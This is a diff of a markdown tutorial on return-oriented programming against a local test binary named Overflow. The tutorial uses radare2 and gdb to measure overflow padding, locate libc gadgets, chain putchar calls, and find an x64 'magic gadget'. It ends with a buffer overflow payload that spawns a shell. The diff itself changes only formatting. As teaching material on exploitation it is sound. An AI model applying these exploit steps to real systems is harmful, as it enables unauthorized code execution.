@@ -50,6 +50,7 @@ subsys   linux
 va       true
 [xf76eac70]>
 ```
+
 This one command reveals some essential things about our binary. It's on x86 architecture, canaries are off, byte sequence order is Little Endian, and NX - byte is enabled etc.
 
 This tool has many properties, but now we are using it to find some usable gadgets to generate ROP - chain. Additionally we test some tool, which helps to find suitable padding for overflowing the instructon pointer register.
@@ -60,6 +61,7 @@ This tool, called as ragg2, is included in radare2.
 It is implementing De Bruijn pattern, and based on characters appearing in register at the moment of overflow, we know the size of padding.
 
 Generating De Bruijn pattern size of 150, straight as input to Overflow program.
+
 ```shell
 $r2 -d  Overflow $(ragg2 -P 150 -r)
 Process with PID 24688 started...
@@ -122,7 +124,7 @@ Excellent another example and explanation about ROP: https://tc.gts3.org/cs6265/
 
 **Now back to the Hello, world! example**
 
-Now, the basic idea to print 'Hello, world!' by using ROP technique, is to chain *putchar* method from libc as many time as we need.
+Now, the basic idea to print 'Hello, world!' by using ROP technique, is to chain _putchar_ method from libc as many time as we need.
 
 We could do this by using single printf method, by putting string as input to local variable, and pass pointer of location of it to printf as argument, but it is not demonstrating ROP and maybe not so interesting.
 
@@ -193,6 +195,7 @@ Let's calculate offset for this address anyway, it works at this situation:
 214dff
 [0x56555586]>
 ```
+
 Offset address would be 0x00214dff for our pop/ret gadget.
 
 When we need the gadget address, we should just add offset to libc base address.
@@ -208,6 +211,7 @@ Putchar :
 
 [0x56555586]>
 ```
+
 Exit can be found same way. This time it is showing offset of function.
 
 Now we have figured out all the addresses. Next we just need to create the payload.
@@ -237,12 +241,11 @@ $ python ROP_hello.py
 $
 ```
 
-
 # Extra: Magic gadgets and x64 System
 
 There is significant difference in x86 and x64 systems about how functions are called. In x86 system, parameters are coming usually from stack. In x64 systems, parameters are usually coming from registers.
 
-Another major difference is on accessing read-only data. x86 is accessing with ```<reg>``` (offset from any register), where x64 is using offset from rip register (RIP-relative addressing).
+Another major difference is on accessing read-only data. x86 is accessing with `<reg>` (offset from any register), where x64 is using offset from rip register (RIP-relative addressing).
 Therefore data accessing is more standardized in x64.
 
 Because of the combination of these properties in x64 systems, we might be able to find easier and larger usable code segments(gadgets) in x64 system than in x86 system.
@@ -253,6 +256,7 @@ Naming of 'magic gadget' implies for all-in-one gadget, which fills some core fu
 Detailed guide for using radare2 to find this magic gadget in x64 system can be found [here](https://0xabe.io/howto/exploit/2016/03/30/Radare2-of-the-Lost-Magic-Gadget.html), but it's shortly showed here as well.
 
 Find library:
+
 ```shell
 $ ldd Overflow
 	linux-vdso.so.1 (0x00007ffff7ffa000)
@@ -261,9 +265,11 @@ $ ldd Overflow
 ```
 
 Analyze x64 libc in Ubuntu 18.04:
->r2 -A /lib/x86_64-linux-gnu/libc.so.6
+
+> r2 -A /lib/x86_64-linux-gnu/libc.so.6
 
 Find string '/bin/sh'
+
 ```shell
 [0x00021cb0]> / /bin/sh
 Searching 7 bytes in [0x0-0x1e6aa0]
@@ -272,7 +278,9 @@ Searching 7 bytes in [0x3e7620-0x3f0ae0]
 hits: 0
 0x001b3e9a hit0_0 .cempty == 1-c/bin/shexit 0canonica.
 ```
+
 Find reference from where it's used and loaded to rdi register:
+
 ```shell
 [0x00021cb0]> axt @0x001b3e9a ~lea rdi
 sub.__environ_168_eb0 0x4f329 [DATA] lea rdi, str.bin_sh
@@ -285,7 +293,9 @@ sub.bin_sh_9c0 0x10a398 [DATA] lea rdi, str.bin_sh
 (nofunc) 0x10f23f [DATA] lea rdi, str.bin_sh
 [0x00021cb0]>
 ```
+
 If we check all these addresses by using:
+
 > pd 10 @'memaddr'
 
 We can finally see, that potential address is 0x4f329
@@ -313,19 +323,22 @@ We can finally see, that potential address is 0x4f329
 |           0x0004f356      e8755a0900     call sym._exit              ; void _exit(int status)
 
 ```
+
 From offset 0x0004f322 we get all needed instructions to spawn a shell. There is clean exit as well.
 
 ### Simple scenario to use offset
- Start program in gdb:
-  > gdb -q Overflow
+
+Start program in gdb:
+
+> gdb -q Overflow
 
 Add breakpoint to the start of the program. Once it reaches it:
 
 > info proc mapping
 
 Example:
-> 0x7ffff79e4000     0x7ffff7bcb000   0x1e7000        0x0 /lib/x86_64-linux-gnu/libc-2.27.so
 
+> 0x7ffff79e4000 0x7ffff7bcb000 0x1e7000 0x0 /lib/x86_64-linux-gnu/libc-2.27.so
 
 Here we can see base addresses of libraries! Let's take first one about libc and add offset to it.
 
@@ -336,9 +349,11 @@ Here we can see base addresses of libraries! Let's take first one about libc and
 0x7ffff7a33342 <do_system+1170>:	0x000039e2	0x48000000
 (gdb)
 ```
+
 If we compare these hex numbers to previous instructions what we found in radare2, they are a match.
 
 Let's overflow with gadget address:
+
 ```shell
 (gdb) r $(python -c 'print "A" * 56 + "\x22\x33\xa3\xf7\xff\x7f"' )
 The program being debugged has been started already.
@@ -349,6 +364,7 @@ $ exit
 [Inferior 1 (process 16576) exited normally]
 (gdb)
 ```
+
 Shell was spawned and exit was clean.
 
 > -- What is the most complex r2 command? q - then you have to deal with real life /o\
